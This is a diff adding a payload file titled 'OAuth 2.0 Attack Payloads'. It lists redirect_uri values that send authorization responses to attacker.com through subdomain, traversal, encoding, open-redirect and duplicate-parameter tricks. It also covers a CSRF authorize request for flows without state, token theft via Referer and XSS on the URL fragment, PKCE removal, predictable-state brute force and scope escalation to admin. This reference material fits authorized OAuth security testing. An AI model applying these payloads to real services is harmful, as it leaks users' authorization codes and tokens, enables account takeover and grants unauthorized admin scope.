@@ -1,0 +1,42 @@
+# OAuth 2.0 Attack Payloads
+# redirect_uri Manipulation
+# 1. Complete replace
+redirect_uri=https://attacker.com/callback
+# 2. Subdomain confusion
+redirect_uri=https://app.com.attacker.com/callback
+# 3. Path traversal
+redirect_uri=https://app.com/../attacker/callback
+redirect_uri=https://app.com/%2e%2e%2fattacker/callback
+# 4. URL encoding tricks
+redirect_uri=https://app.com%40attacker.com/callback
+redirect_uri=https://attacker.com%23app.com/callback
+# 5. Open redirect chain
+redirect_uri=https://app.com/oauth/callback?next=https://attacker.com
+# 6. Multiple redirect_uri params
+redirect_uri=https://app.com/callback&redirect_uri=https://attacker.com
+
+# CSRF on Authorization (no state param)
+# If state parameter is missing or static:
+GET /authorize?response_type=code&client_id=CLIENT_ID&redirect_uri=https://app.com/callback&scope=openid
+# → Attacker binds their own social account to victim's app account
+
+# Token Leakage via Referer
+# If access_token in URL fragment:
+# → Victim clicks external link on authenticated page
+# → Referer header leaks token to attacker's server
+
+# Implicit Flow Token Theft
+# access_token in URL fragment → can be read by JavaScript on the page
+# → XSS on app.com → window.location.hash → extract token
+
+# PKCE Bypass
+# If PKCE is not enforced on server-side:
+# → Remove code_challenge and code_verifier from the flow
+# Without PKCE, authorization code interception is possible
+
+# State parameter brute-force (if short/weak)
+# state=1234 → state=1235 → Predictable state bypasses CSRF protection
+
+# Scope upgrade
+# scope=read → scope=read+write+admin
+# scope=openid → scope=openid+profile+email+admin
